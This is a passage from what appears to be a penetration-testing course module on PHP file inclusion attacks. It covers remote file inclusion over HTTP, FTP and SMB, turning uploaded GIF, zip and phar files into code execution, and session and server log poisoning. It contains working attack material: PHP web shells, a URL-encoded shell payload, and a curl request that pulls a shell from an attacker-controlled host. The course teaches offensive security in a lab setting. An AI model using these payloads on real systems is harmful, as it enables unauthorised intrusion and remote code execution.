+<li>You may only control a portion of the filename and not the entire protocol wrapper (ex: <code>http://</code>, <code>ftp://</code>, <code>https://</code>).</li>
+<li>The configuration may prevent RFI altogether, as most modern web servers disable including remote files by default.</li>
+</ol>
+<p>Furthermore, as we may note in the above table, some functions do allow including remote URLs but do not allow code execution. In this case, we would still be able to exploit the vulnerability to enumerate local ports and web applications through SSRF.</p>
+<h2 id="section-6-h2-2" class="anchored">Verify RFI</h2>
+<p>In most languages, including remote URLs is considered as a dangerous practice as it may allow for such vulnerabilities. This is why remote URL inclusion is usually disabled by default. For example, any remote URL inclusion in PHP would require the <code>allow_url_include</code> setting to be enabled. We can check whether this setting is enabled through LFI, as we did in the previous section:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo 'W1BIUF0KCjs7Ozs7Ozs7O...SNIP...4KO2ZmaS5wcmVsb2FkPQo=' | base64 -d | grep allow_url_include
+
+allow_url_include = On
+</code></pre></div><p>However, this may not always be reliable, as even if this setting is enabled, the vulnerable function may not allow remote URL inclusion to begin with. So, a more reliable way to determine whether an LFI vulnerability is also vulnerable to RFI is to <code>try and include a URL</code>, and see if we can get its content. At first, <code>we should always start by trying to include a local URL</code> to ensure our attempt does not get blocked by a firewall or other security measures. So, let's use (<code>http://127.0.0.1:80/index.php</code>) as our input string and see if it gets included:
+<img class="md-image" src="../../assets/media/00/00180d2b31b42ac0.webp" alt="Shipping containers and cranes at a port with user and PHP error information displayed." width="1600" height="665" loading="lazy" decoding="async" data-full="../../assets/media/00/00180d2b31b42ac0.webp" data-caption="Shipping containers and cranes at a port with user and PHP error information displayed."></p>
+<p>As we can see, the <code>index.php</code> page got included in the vulnerable section (i.e. History Description), so the page is indeed vulnerable to RFI, as we are able to include URLs. Furthermore, the <code>index.php</code> page did not get included as source code text but got executed and rendered as PHP, so the vulnerable function also allows PHP execution, which may allow us to execute code if we include a malicious PHP script that we host on our machine.</p>
+<p>We also see that we were able to specify port <code>80</code> and get the web application on that port. If the back-end server hosted any other local web applications (e.g. port <code>8080</code>), then we may be able to access them through the RFI vulnerability by applying SSRF techniques on it.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> It may not be ideal to include the vulnerable page itself (i.e. index.php), as this may cause a recursive inclusion loop and cause a DoS to the back-end server.</p>
+    </div>
+</div>
+<h2 id="section-6-h2-3" class="anchored">Remote Code Execution with RFI</h2>
+<p>The first step in gaining remote code execution is creating a malicious script in the language of the web application, PHP in this case. We can use a custom web shell we download from the internet, use a reverse shell script, or write our own basic web shell as we did in the previous section, which is what we will do in this case:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo '&lt;?php system($_GET["cmd"]); ?&gt;' &gt; shell.php
+</code></pre></div><p>Now, all we need to do is host this script and include it through the RFI vulnerability. It is a good idea to listen on a common HTTP port like <code>80</code> or <code>443</code>, as these ports may be whitelisted in case the vulnerable web application has a firewall preventing outgoing connections. Furthermore, we may host the script through an FTP service or an SMB service, as we will see next.</p>
+<h2 id="section-6-h2-4" class="anchored">HTTP</h2>
+<p>Now, we can start a server on our machine with a basic python server with the following command, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo python3 -m http.server &lt;LISTENING_PORT&gt;
+Serving HTTP on 0.0.0.0 port &lt;LISTENING_PORT&gt; (http://0.0.0.0:&lt;LISTENING_PORT&gt;/) ...
+</code></pre></div><p>Now, we can include our local shell through RFI, like we did earlier, but using <code>&lt;OUR_IP&gt;</code> and our <code>&lt;LISTENING_PORT&gt;</code>. We will also specify the command to be executed with <code>&amp;cmd=id</code>:
+<img class="md-image" src="../../assets/media/cc/ccc78afdbfd11273.webp" alt="Shipping containers and cranes at a port with user data information displayed." width="729" height="203" loading="lazy" decoding="async" data-full="../../assets/media/cc/ccc78afdbfd11273.webp" data-caption="Shipping containers and cranes at a port with user data information displayed."></p>
+<p>As we can see, we did get a connection on our python server, and the remote shell was included, and we executed the specified command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo python3 -m http.server &lt;LISTENING_PORT&gt;
+Serving HTTP on 0.0.0.0 port &lt;LISTENING_PORT&gt; (http://0.0.0.0:&lt;LISTENING_PORT&gt;/) ...
+
+SERVER_IP - - [SNIP] "GET /shell.php HTTP/1.0" 200 -
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Tip:</b> We can examine the connection on our machine to ensure the request is being sent as we specified it. For example, if we saw an extra extension (.php) was appended to the request, then we can omit it from our payload</p>
+    </div>
+</div>
+<h2 id="section-6-h2-5" class="anchored">FTP</h2>
+<p>As mentioned earlier, we may also host our script through the FTP protocol. We can start a basic FTP server with Python's <code>pyftpdlib</code>, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo python -m pyftpdlib -p 21
+
+[SNIP] &gt;&gt;&gt; starting FTP server on 0.0.0.0:21, pid=23686 &lt;&lt;&lt;
+[SNIP] concurrency model: async
+[SNIP] masquerade (NAT) address: None
+[SNIP] passive ports: None
+</code></pre></div><p>This may also be useful in case http ports are blocked by a firewall or the <code>http://</code> string gets blocked by a WAF. To include our script, we can repeat what we did earlier, but use the <code>ftp://</code> scheme in the URL, as follows:
+<img class="md-image" src="../../assets/media/cc/ccc78afdbfd11273.webp" alt="Shipping containers and cranes at a port with user data information displayed." width="729" height="203" loading="lazy" decoding="async" data-full="../../assets/media/cc/ccc78afdbfd11273.webp" data-caption="Shipping containers and cranes at a port with user data information displayed."></p>
+<p>As we can see, this worked very similarly to our http attack, and the command was executed. By default, PHP tries to authenticate as an anonymous user. If the server requires valid authentication, then the credentials can be specified in the URL, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">curl 'http://&lt;SERVER_IP&gt;:&lt;PORT&gt;/index.php?language=ftp://user:pass@&lt;OUR_IP&gt;/shell.php&amp;cmd=id'
+...SNIP...
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+</code></pre></div><h2 id="section-6-h2-6" class="anchored">SMB</h2>
+<p>If the vulnerable web application is hosted on a Windows server (which we can tell from the server version in the HTTP response headers), then we do not need the <code>allow_url_include</code> setting to be enabled for RFI exploitation, as we can utilize the SMB protocol for the remote file inclusion. This is because Windows treats files on remote SMB servers as normal files, which can be referenced directly with a UNC path.</p>
+<p>We can spin up an SMB server using <code>Impacket's smbserver.py</code>, which allows anonymous authentication by default, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">impacket-smbserver -smb2support share $(pwd)
+Impacket v0.9.24 - Copyright 2021 SecureAuth Corporation
+
+[*] Config file parsed
+[*] Callback added for UUID 4B324FC8-1670-01D3-1278-5A47BF6EE188 V:3.0
+[*] Callback added for UUID 6BFFD098-A112-3610-9833-46C3F87E345A V:1.0
+[*] Config file parsed
+[*] Config file parsed
+[*] Config file parsed
+</code></pre></div><p>Now, we can include our script by using a UNC path (e.g. <code>\\&lt;OUR_IP&gt;\share\shell.php</code>), and specify the command with (<code>&amp;cmd=whoami</code>) as we did earlier:
+<img class="md-image" src="../../assets/media/6c/6cf0e54a73d8f93b.webp" alt="Shipping containers and cranes at a port with NT AUTHORITY\IUSR information displayed." width="1325" height="289" loading="lazy" decoding="async" data-full="../../assets/media/6c/6cf0e54a73d8f93b.webp" data-caption="Shipping containers and cranes at a port with NT AUTHORITY\IUSR information displayed."></p>
+<p>As we can see, this attack works in including our remote script, and we do not need any non-default settings to be enabled. However, we must note that this technique is <code>more likely to work if we were on the same network</code>, as accessing remote SMB servers over the internet may be disabled by default, depending on the Windows server configurations.</p>
+</div></section>
+<section class="lesson" id="section-7" data-section="7"><div class="lesson-kicker">Bagian 07</div><h1>LFI and File Uploads<a class="anchor" href="#section-7" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>File upload functionalities are ubiquitous in most modern web applications, as users usually need to configure their profile and usage of the web application by uploading their data. For attackers, the ability to store files on the back-end server may extend the exploitation of many vulnerabilities, like a file inclusion vulnerability.</p>
+<p>The <a href="https://academy.hackthebox.com/module/details/136" title="Tautan asli mengarah ke HTB Academy: /module/details/136" target="_blank" rel="noopener noreferrer">File Upload Attacks</a> module covers different techniques on how to exploit file upload forms and functionalities. However, for the attack we are going to discuss in this section, we do not require the file upload form to be vulnerable, but merely allow us to upload files. If the vulnerable function has code <code>Execute</code> capabilities, then the code within the file we upload will get executed if we include it, regardless of the file extension or file type. For example, we can upload an image file (e.g. <code>image.jpg</code>), and store a PHP web shell code within it 'instead of image data', and if we include it through the LFI vulnerability, the PHP code will get executed and we will have remote code execution.</p>
+<p>As mentioned in the first section, the following are the functions that allow executing code with file inclusion, any of which would work with this section's attacks:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Function</strong></th>
+<th style="text-align:center"><strong>Read Content</strong></th>
+<th style="text-align:center"><strong>Execute</strong></th>
+<th style="text-align:center"><strong>Remote URL</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>PHP</strong></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+</tr>
+<tr>
+<td><code>include()</code>/<code>include_once()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+</tr>
+<tr>
+<td><code>require()</code>/<code>require_once()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">❌</td>
+</tr>
+<tr>
+<td><strong>NodeJS</strong></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+</tr>
+<tr>
+<td><code>res.render()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">❌</td>
+</tr>
+<tr>
+<td><strong>Java</strong></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+</tr>
+<tr>
+<td><code>import</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+</tr>
+<tr>
+<td><strong>.NET</strong></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+</tr>
+<tr>
+<td><code>include</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+</tr>
+</tbody>
+</table></div><hr>
+<h2 id="section-7-h2-1" class="anchored">Image upload</h2>
+<p>Image upload is very common in most modern web applications, as uploading images is widely regarded as safe if the upload function is securely coded. However, as discussed earlier, the vulnerability, in this case, is not in the file upload form but the file inclusion functionality.</p>
+<h4>Crafting Malicious Image</h4>
+<p>Our first step is to create a malicious image containing a PHP web shell code that still looks and works as an image. So, we will use an allowed image extension in our file name (e.g. <code>shell.gif</code>), and should also include the image magic bytes at the beginning of the file content (e.g. <code>GIF8</code>), just in case the upload form checks for both the extension and content type as well. We can do so as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo 'GIF8&lt;?php system($_GET["cmd"]); ?&gt;' &gt; shell.gif
+</code></pre></div><p>This file on its own is completely harmless and would not affect normal web applications in the slightest. However, if we combine it with an LFI vulnerability, then we may be able to reach remote code execution.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> We are using a <code>GIF</code> image in this case since its magic bytes are easily typed, as they are ASCII characters, while other extensions have magic bytes in binary that we would need to URL encode. However, this attack would work with any allowed image or file type. The <a href="https://academy.hackthebox.com/module/details/136" title="Tautan asli mengarah ke HTB Academy: /module/details/136" target="_blank" rel="noopener noreferrer">File Upload Attacks</a> module goes more in depth for file type attacks, and the same logic can be applied here.</p>
+    </div>
+</div>
+<p>Now, we need to upload our malicious image file. To do so, we can go to the <code>Profile Settings</code> page and click on the avatar image to select our image, and then click on upload and our image should get successfully uploaded:
+<img class="md-image" src="../../assets/media/61/61991dcca247402c.webp" alt="Profile image upload interface with a successful upload message." width="877" height="385" loading="lazy" decoding="async" data-full="../../assets/media/61/61991dcca247402c.webp" data-caption="Profile image upload interface with a successful upload message."></p>
+<h4>Uploaded File Path</h4>
+<p>Once we've uploaded our file, all we need to do is include it through the LFI vulnerability. To include the uploaded file, we need to know the path to our uploaded file. In most cases, especially with images, we would get access to our uploaded file and can get its path from its URL. In our case, if we inspect the source code after uploading the image, we can get its URL:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">img</span> <span class="hljs-attr">src</span>=<span class="hljs-string">"/profile_images/shell.gif"</span> <span class="hljs-attr">class</span>=<span class="hljs-string">"profile-image"</span> <span class="hljs-attr">id</span>=<span class="hljs-string">"profile-image"</span>&gt;</span>
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> As we can see, we can use `/profile_images/shell.gif` for the file path. If we do not know where the file is uploaded, then we can fuzz for an uploads directory, and then fuzz for our uploaded file, though this may not always work as some web applications properly hide the uploaded files.</p>
+    </div>
+</div>
+<p>With the uploaded file path at hand, all we need to do is to include the uploaded file in the LFI vulnerable function, and the PHP code should get executed, as follows:
+<img class="md-image" src="../../assets/media/55/55b5f5df957c1005.webp" alt="Shipping containers and cranes at a port with user data information displayed." width="719" height="204" loading="lazy" decoding="async" data-full="../../assets/media/55/55b5f5df957c1005.webp" data-caption="Shipping containers and cranes at a port with user data information displayed."></p>
+<p>As we can see, we included our file and successfully executed the <code>id</code> command.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> To include to our uploaded file, we used <code>./profile_images/</code> as in this case the LFI vulnerability does not prefix any directories before our input. In case it did prefix a directory before our input, then we simply need to <code>../</code> out of that directory and then use our URL path, as we learned in previous sections.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-7-h2-2" class="anchored">Zip Upload</h2>
+<p>As mentioned earlier, the above technique is very reliable and should work in most cases and with most web frameworks, as long as the vulnerable function allows code execution. There are a couple of other PHP-only techniques that utilize PHP wrappers to achieve the same goal. These techniques may become handy in some specific cases where the above technique does not work.</p>
+<p>We can utilize the <a href="https://www.php.net/manual/en/wrappers.compression.php" target="_blank" rel="noopener noreferrer">zip</a> wrapper to execute PHP code. However, this wrapper isn't enabled by default, so this method may not always work. To do so, we can start by creating a PHP web shell script and zipping it into a zip archive (named <code>shell.jpg</code>), as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo '&lt;?php system($_GET["cmd"]); ?&gt;' &gt; shell.php &amp;&amp; zip shell.jpg shell.php
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> Even though we named our zip archive as (shell.jpg), some upload forms may still detect our file as a zip archive through content-type tests and disallow its upload, so this attack has a higher chance of working if the upload of zip archives is allowed.</p>
+    </div>
+</div>
+<p>Once we upload the <code>shell.jpg</code> archive, we can include it with the <code>zip</code> wrapper as (<code>zip://shell.jpg</code>), and then refer to any files within it with <code>#shell.php</code> (URL encoded). Finally, we can execute commands as we always do with <code>&amp;cmd=id</code>, as follows:
+<img class="md-image" src="../../assets/media/63/63a1369f50ebe9f1.webp" alt="Shipping containers and cranes at a port with user data and a PHP notice about an undefined variable." width="1406" height="305" loading="lazy" decoding="async" data-full="../../assets/media/63/63a1369f50ebe9f1.webp" data-caption="Shipping containers and cranes at a port with user data and a PHP notice about an undefined variable."></p>
+<p>As we can see, this method also works in executing commands through zipped PHP scripts.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> We added the uploads directory (<code>./profile_images/</code>) before the file name, as the vulnerable page (<code>index.php</code>) is in the main directory.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-7-h2-3" class="anchored">Phar Upload</h2>
+<p>Finally, we can use the <code>phar://</code> wrapper to achieve a similar result. To do so, we will first write the following PHP script into a <code>shell.php</code> file:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span>
+<span class="hljs-variable">$phar</span> = <span class="hljs-keyword">new</span> <span class="hljs-title class_">Phar</span>(<span class="hljs-string">'shell.phar'</span>);
+<span class="hljs-variable">$phar</span>-&gt;<span class="hljs-title function_ invoke__">startBuffering</span>();
+<span class="hljs-variable">$phar</span>-&gt;<span class="hljs-title function_ invoke__">addFromString</span>(<span class="hljs-string">'shell.txt'</span>, <span class="hljs-string">'&lt;?php system($_GET["cmd"]); ?&gt;'</span>);
+<span class="hljs-variable">$phar</span>-&gt;<span class="hljs-title function_ invoke__">setStub</span>(<span class="hljs-string">'&lt;?php __HALT_COMPILER(); ?&gt;'</span>);
+
+<span class="hljs-variable">$phar</span>-&gt;<span class="hljs-title function_ invoke__">stopBuffering</span>();
+</code></pre></div><p>This script can be compiled into a <code>phar</code> file that when called would write a web shell to a <code>shell.txt</code> sub-file, which we can interact with. We can compile it into a <code>phar</code> file and rename it to <code>shell.jpg</code> as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">php --define phar.readonly=0 shell.php &amp;&amp; mv shell.phar shell.jpg
+</code></pre></div><p>Now, we should have a phar file called <code>shell.jpg</code>. Once we upload it to the web application, we can simply call it with <code>phar://</code> and provide its URL path, and then specify the phar sub-file with <code>/shell.txt</code> (URL encoded) to get the output of the command we specify with (<code>&amp;cmd=id</code>), as follows:
+<img class="md-image" src="../../assets/media/cc/ccc78afdbfd11273.webp" alt="Shipping containers and cranes at a port with user data information displayed." width="729" height="203" loading="lazy" decoding="async" data-full="../../assets/media/cc/ccc78afdbfd11273.webp" data-caption="Shipping containers and cranes at a port with user data information displayed."></p>
+<p>As we can see, the <code>id</code> command was successfully executed. Both the <code>zip</code> and <code>phar</code> wrapper methods should be considered as alternative methods in case the first method did not work, as the first method we discussed is the most reliable among the three.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> There is another (obsolete) LFI/uploads attack worth noting, which occurs if file uploads is enabled in the PHP configurations and the <code>phpinfo()</code> page is somehow exposed to us. However, this attack is not very common, as it has very specific requirements for it to work (LFI + uploads enabled + old PHP + exposed phpinfo()). If you are interested in knowing more about it, you can refer to <a href="https://hacktricks.wiki/en/pentesting-web/file-inclusion/lfi2rce-via-phpinfo.html" target="_blank" rel="noopener noreferrer">This Link</a>.</p>
+    </div>
+</div>
+</div></section>
+<section class="lesson" id="section-8" data-section="8"><div class="lesson-kicker">Bagian 08</div><h1>Log Poisoning<a class="anchor" href="#section-8" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>We have seen in previous sections that if we include any file that contains PHP code, it will get executed, as long as the vulnerable function has the <code>Execute</code> privileges. The attacks we will discuss in this section all rely on the same concept: Writing PHP code in a field we control that gets logged into a log file (i.e. <code>poison</code>/<code>contaminate</code> the log file), and then include that log file to execute the PHP code. For this attack to work, the PHP web application should have read privileges over the logged files, which vary from one server to another.</p>
+<p>As was the case in the previous section, any of the following functions with <code>Execute</code> privileges should be vulnerable to these attacks:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Function</strong></th>
+<th style="text-align:center"><strong>Read Content</strong></th>
+<th style="text-align:center"><strong>Execute</strong></th>
+<th style="text-align:center"><strong>Remote URL</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>PHP</strong></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+</tr>
+<tr>
+<td><code>include()</code>/<code>include_once()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+</tr>
+<tr>
+<td><code>require()</code>/<code>require_once()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">❌</td>
+</tr>
+<tr>
+<td><strong>NodeJS</strong></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+</tr>
+<tr>
+<td><code>res.render()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">❌</td>
+</tr>
+<tr>
+<td><strong>Java</strong></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+</tr>
+<tr>
+<td><code>import</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+</tr>
+<tr>
+<td><strong>.NET</strong></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+</tr>
+<tr>
+<td><code>include</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+</tr>
+</tbody>
+</table></div><hr>
+<h2 id="section-8-h2-1" class="anchored">PHP Session Poisoning</h2>
+<p>Most PHP web applications utilize <code>PHPSESSID</code> cookies, which can hold specific user-related data on the back-end, so the web application can keep track of user details through their cookies. These details are stored in <code>session</code> files on the back-end, and saved in <code>/var/lib/php/sessions/</code> on Linux and in <code>C:\Windows\Temp\</code> on Windows. The name of the file that contains our user's data matches the name of our <code>PHPSESSID</code> cookie with the <code>sess_</code> prefix. For example, if the <code>PHPSESSID</code> cookie is set to <code>el4ukv0kqbvoirg7nkp4dncpk3</code>, then its location on disk would be <code>/var/lib/php/sessions/sess_el4ukv0kqbvoirg7nkp4dncpk3</code>.</p>
+<p>The first thing we need to do in a PHP Session Poisoning attack is to examine our PHPSESSID session file and see if it contains any data we can control and poison. So, let's first check if we have a <code>PHPSESSID</code> cookie set to our session:
+<img class="md-image" src="../../assets/media/87/87fc73c240df3334.webp" alt="image" width="1600" height="559" loading="lazy" decoding="async" data-full="../../assets/media/87/87fc73c240df3334.webp" data-caption="image"></p>
+<p>As we can see, our <code>PHPSESSID</code> cookie value is <code>nhhv8i0o6ua4g88bkdl9u1fdsd</code>, so it should be stored at <code>/var/lib/php/sessions/sess_nhhv8i0o6ua4g88bkdl9u1fdsd</code>. Let's try include this session file through the LFI vulnerability and view its contents:
+<img class="md-image" src="../../assets/media/10/101be7e0a53d96cc.webp" alt="Shipping containers and cranes at a port with browser console displaying PHP session information." width="1600" height="237" loading="lazy" decoding="async" data-full="../../assets/media/10/101be7e0a53d96cc.webp" data-caption="Shipping containers and cranes at a port with browser console displaying PHP session information."></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> As you may easily guess, the cookie value will differ from one session to another, so you need to use the cookie value you find in your own session to perform the same attack.</p>
+    </div>
+</div>
+<p>We can see that the session file contains two values: <code>page</code>, which shows the selected language page, and <code>preference</code>, which shows the selected language. The <code>preference</code> value is not under our control, as we did not specify it anywhere and must be automatically specified. However, the <code>page</code> value is under our control, as we can control it through the <code>?language=</code> parameter.</p>
+<p>Let's try setting the value of <code>page</code> a custom value (e.g. <code>language parameter</code>) and see if it changes in the session file. We can do so by simply visiting the page with <code>?language=session_poisoning</code> specified, as follows:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-symbol">http:</span>//&lt;<span class="hljs-title class_">SERVER_IP</span>&gt;<span class="hljs-symbol">:&lt;PORT&gt;/index</span>.php?language=session_poisoning
+</code></pre></div><p>Now, let's include the session file once again to look at the contents:
+<img class="md-image" src="../../assets/media/d2/d2a64606cb7b07c8.webp" alt="Shipping containers and cranes at a port with PHP notice about an undefined variable." width="1600" height="435" loading="lazy" decoding="async" data-full="../../assets/media/d2/d2a64606cb7b07c8.webp" data-caption="Shipping containers and cranes at a port with PHP notice about an undefined variable."></p>
+<p>This time, the session file contains <code>session_poisoning</code> instead of <code>es.php</code>, which confirms our ability to control the value of <code>page</code> in the session file. Our next step is to perform the <code>poisoning</code> step by writing PHP code to the session file. We can write a basic PHP web shell by changing the <code>?language=</code> parameter to a URL encoded web shell, as follows:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-attribute">http</span>://&lt;SERVER_IP&gt;:&lt;PORT&gt;/index.php?language=%<span class="hljs-number">3</span>C%<span class="hljs-number">3</span>Fphp%<span class="hljs-number">20</span>system%<span class="hljs-number">28</span>%<span class="hljs-number">24</span>_GET%<span class="hljs-number">5</span>B%<span class="hljs-number">22</span>cmd%<span class="hljs-number">22</span>%<span class="hljs-number">5</span>D%<span class="hljs-number">29</span>%<span class="hljs-number">3</span>B%<span class="hljs-number">3</span>F%<span class="hljs-number">3</span>E
+</code></pre></div><p>Finally, we can include the session file and use the <code>&amp;cmd=id</code> to execute a commands:
+<img class="md-image" src="../../assets/media/fb/fb69336cb1717dc8.webp" alt="Shipping containers and cranes at a port with PHP notice about an undefined variable." width="1600" height="265" loading="lazy" decoding="async" data-full="../../assets/media/fb/fb69336cb1717dc8.webp" data-caption="Shipping containers and cranes at a port with PHP notice about an undefined variable."></p>
+<div class="card bg-light">
+    <div class="card-body">
+                 <p class="mb-0">Note: To execute another command, the session file has to be poisoned with the web shell again, as it gets overwritten with <code>/var/lib/php/sessions/sess_nhhv8i0o6ua4g88bkdl9u1fdsd</code> after our last inclusion. Ideally, we would use the poisoned web shell to write a permanent web shell to the web directory, or send a reverse shell for easier interaction.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-8-h2-2" class="anchored">Server Log Poisoning</h2>
+<p>Both <code>Apache</code> and <code>Nginx</code> maintain various log files, such as <code>access.log</code> and <code>error.log</code>. The <code>access.log</code> file contains various information about all requests made to the server, including each request's <code>User-Agent</code> header. As we can control the <code>User-Agent</code> header in our requests, we can use it to poison the server logs as we did above.</p>
+<p>Once poisoned, we need to include the logs through the LFI vulnerability, and for that we need to have read-access over the logs. <code>Nginx</code> logs are readable by low privileged users by default (e.g. <code>www-data</code>), while the <code>Apache</code> logs are only readable by users with high privileges (e.g. <code>root</code>/<code>adm</code> groups). However, in older or misconfigured <code>Apache</code> servers, these logs may be readable by low-privileged users.</p>
+<p>By default, <code>Apache</code> logs are located in <code>/var/log/apache2/</code> on Linux and in <code>C:\xampp\apache\logs\</code> on Windows, while <code>Nginx</code> logs are located in <code>/var/log/nginx/</code> on Linux and in <code>C:\nginx\log\</code> on Windows. However, the logs may be in a different location in some cases, so we may use an <a href="https://github.com/danielmiessler/SecLists/tree/master/Fuzzing/LFI" target="_blank" rel="noopener noreferrer">LFI Wordlist</a> to fuzz for their locations, as will be discussed in the next section.</p>
+<p>So, let's try including the Apache access log from <code>/var/log/apache2/access.log</code>, and see what we get:
+<img class="md-image" src="../../assets/media/fc/fcf23d306e0ab0af.webp" alt="Shipping containers and cranes at a port with server log entries displayed." width="1600" height="545" loading="lazy" decoding="async" data-full="../../assets/media/fc/fcf23d306e0ab0af.webp" data-caption="Shipping containers and cranes at a port with server log entries displayed."></p>
+<p>As we can see, we can read the log. The log contains the <code>remote IP address</code>, <code>request page</code>, <code>response code</code>, and the <code>User-Agent</code> header. As mentioned earlier, the <code>User-Agent</code> header is controlled by us through the HTTP request headers, so we should be able to poison this value.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Tip:</b> Logs tend to be huge, and loading them in an LFI vulnerability may take a while to load, or even crash the server in worst-case scenarios. So, be careful and efficient with them in a production environment, and don't send unnecessary requests.</p>
+    </div>
+</div>
+<p>To do so, we will use <code>Burp Suite</code> to intercept our earlier LFI request and modify the <code>User-Agent</code> header to <code>Apache Log Poisoning</code>:
+<img class="md-image" src="../../assets/media/fe/fe578b7ead718c43.webp" alt="image" width="1269" height="730" loading="lazy" decoding="async" data-full="../../assets/media/fe/fe578b7ead718c43.webp" data-caption="image"></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> As all requests to the server get logged, we can poison any request to the web application, and not necessarily the LFI one as we did above.</p>
+    </div>
+</div>
+<p>As expected, our custom User-Agent value is visible in the included log file. Now, we can poison the <code>User-Agent</code> header by setting it to a basic PHP web shell:
+<img class="md-image" src="../../assets/media/eb/eb0d624577ffcf41.webp" alt="HTTP request and response showing Apache log poisoning with PHP notice about an undefined variable." width="1268" height="297" loading="lazy" decoding="async" data-full="../../assets/media/eb/eb0d624577ffcf41.webp" data-caption="HTTP request and response showing Apache log poisoning with PHP notice about an undefined variable."></p>
+<p>We may also poison the log by sending a request through cURL, as follows:</p>
